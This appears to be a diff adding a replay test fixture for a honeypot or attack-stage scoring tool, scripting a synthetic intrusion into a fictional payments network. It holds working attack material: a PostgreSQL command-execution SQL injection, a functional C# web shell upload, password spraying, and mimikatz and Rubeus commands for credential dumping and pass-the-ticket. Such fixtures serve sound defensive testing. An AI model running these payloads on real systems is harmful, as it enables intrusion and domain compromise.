@@ -1,0 +1,68 @@
+# A synthetic attack run. Several workers on different addresses, each a new
+# session until an issued credential links it to the others; the sequence climbs every stage:
+# recon (0), an exposed backup and a cracked admin login (3), SQL injection to the database host,
+# a web shell, a mapped share and a hop to the file server (4), a Domain Admin's hash, a ticket and
+# the DC (5). Run: go run ./cmd/labrea -replay testdata/replay/full-attack.yaml
+name: full-attack
+steps:
+  # worker A: crawler and backup finder
+  - request: {path: /, from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)"}
+    expect: {status: 200, stage: 0}
+  - request: {path: /web.config, from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)"}
+    expect: {status: 403, stage: 0}
+  - request: {path: "/backups/${backup_file}", from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)"}
+    expect: {status: 200, stage: 3}
+    capture: {admin_pw: '\n1\tadmin\t([^\t]+)\t'}
+  # worker B: password guesser, then the dumped password, which links B to A
+  - request: {path: "${admin_login}", from: 198.51.100.21, user_agent: python-requests/2.31.0, form: {ctl00$MainContent$txtUsername: admin, ctl00$MainContent$txtPassword: admin}}
+    expect: {status: 200, stage: 1}
+  - request: {path: "${admin_login}", from: 198.51.100.21, user_agent: python-requests/2.31.0, form: {ctl00$MainContent$txtUsername: admin, ctl00$MainContent$txtPassword: "${admin_pw}"}}
+    expect: {status: 302, stage: 3}
+  # worker C: SQL injection to a command on the database host
+  - request: {path: "/Track.aspx?ref=%27", from: 198.51.100.22, user_agent: "sqlmap/1.10.12#stable (https://sqlmap.org)"}
+    expect: {contains: ["42601"], stage: 1}
+  - request: {path: "/Track.aspx?ref=%27;CREATE%20TABLE%20o(t%20text);COPY%20o%20FROM%20PROGRAM%20%27id;hostname%27--", from: 198.51.100.22, user_agent: "sqlmap/1.10.12#stable (https://sqlmap.org)"}
+    expect: {stage: 2}
+  - request: {path: "/Track.aspx?ref=%27%20UNION%20SELECT%20string_agg(t,%27|%27),NULL,NULL%20FROM%20o--", from: 198.51.100.22, user_agent: "sqlmap/1.10.12#stable (https://sqlmap.org)"}
+    expect: {contains: ["uid=112(postgres)", "bwp-db01"]}
+  # worker A again: a web shell through the KYC upload
+  - request: {path: /kyc/Upload.aspx, from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)", upload: {name: sh.ASHX, data: "<%@ WebHandler Language=\"C#\" Class=\"H\" %>\nusing System.Diagnostics;\npublic class H : System.Web.IHttpHandler { public void ProcessRequest(System.Web.HttpContext c) {\n var p = new ProcessStartInfo(\"cmd.exe\", \"/c \" + c.Request[\"c\"]); p.UseShellExecute = false; p.RedirectStandardOutput = true;\n c.Response.Write(Process.Start(p).StandardOutput.ReadToEnd()); }\n public bool IsReusable { get { return false; } } }"}}
+    expect: {contains: [uploaded]}
+    capture: {shell: 'href="([^"]+sh\.ASHX)"', dir: 'href="/uploads/kyc/(CUS-\d+)/'}
+  - request: {path: "${shell}", from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)", form: {c: whoami}}
+    expect: {contains: ['iis apppool\bwpay'], stage: 3}
+  - request: {path: "${shell}", from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)", form: {c: 'type C:\Temp\settle-export.bat'}}
+    capture: {svc_pw: 'svc_settle ([^\s]+)\r'}
+  - request: {path: "${shell}", from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)", form: {c: 'net group "Domain Admins" /domain'}}
+    expect: {contains: [adm.n.okafor]}
+  # worker D: the service password over SMB, Kerberos, WinRM and RDP from the bot's own host
+  - logon: {service: smb, user: svc_settle, password: "Summer2026!", from: 203.0.113.50}
+    expect: {ok: false, stage: 1}
+  - logon: {service: smb, user: svc_settle, password: "${svc_pw}", from: 203.0.113.50}
+    expect: {ok: true, stage: 4}
+  - logon: {service: kerberos, user: svc_settle, password: "${svc_pw}", from: 203.0.113.51}
+    expect: {ok: true, stage: 4}
+  - logon: {service: winrm, user: svc_settle, password: "Summer2026!", from: 203.0.113.52}
+    expect: {ok: false}
+  - logon: {service: winrm, user: svc_settle, password: "${svc_pw}", from: 203.0.113.52}
+    expect: {ok: true, stage: 4}
+  - logon: {service: rdp, user: svc_settle, password: "Summer2026!", from: 203.0.113.53}
+    expect: {ok: false}
+  - logon: {service: rdp, user: svc_settle, password: "${svc_pw}", from: 203.0.113.53}
+    expect: {ok: true, stage: 4}
+  # worker A: the hop to the file server, a logged-on admin's hash, a ticket, the DC
+  - request: {path: "${shell}", from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)", form: {c: 'net use \\bwp-fs01\c$ /user:BWPAY\svc_settle ${svc_pw}'}}
+    expect: {contains: ["completed successfully"], stage: 4}
+  - request: {path: /kyc/Upload.aspx, from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)", upload: {name: m.jpg, data: "MZ\u0000\u0000 gentilkiwi mimikatz"}}
+    expect: {contains: [uploaded]}
+  - request: {path: /kyc/Upload.aspx, from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)", upload: {name: r.jpg, data: "MZ\u0000\u0000 Rubeus.exe Rubeus.Commands"}}
+    expect: {contains: [uploaded]}
+  - request: {path: "${shell}", from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)", form: {c: 'cd C:\inetpub\bwpay\uploads\kyc\${dir} & copy m.jpg m.exe & copy r.jpg r.exe & copy m.exe \\bwp-fs01\c$\Windows\Temp\m.exe'}}
+    expect: {contains: ["1 file(s) copied."]}
+  - request: {path: "${shell}", from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)", form: {c: 'winrs -r:bwp-fs01 -u:BWPAY\svc_settle -p:${svc_pw} C:\Windows\Temp\m.exe privilege::debug sekurlsa::logonpasswords exit'}}
+    expect: {contains: [adm.n.okafor]}
+    capture: {nt: 'NTLM     : ([0-9a-f]{32})'}
+  - request: {path: "${shell}", from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)", form: {c: 'C:\inetpub\bwpay\uploads\kyc\${dir}\r.exe asktgt /user:adm.n.okafor /rc4:${nt} /ptt'}}
+    expect: {contains: ["Ticket successfully imported"], stage: 5}
+  - request: {path: "${shell}", from: 198.51.100.20, user_agent: "Mozilla/5.0 (compatible; scanner)", form: {c: 'dir \\bwp-dc01\c$\Windows\NTDS'}}
+    expect: {contains: [ntds.dit], stage: 5}
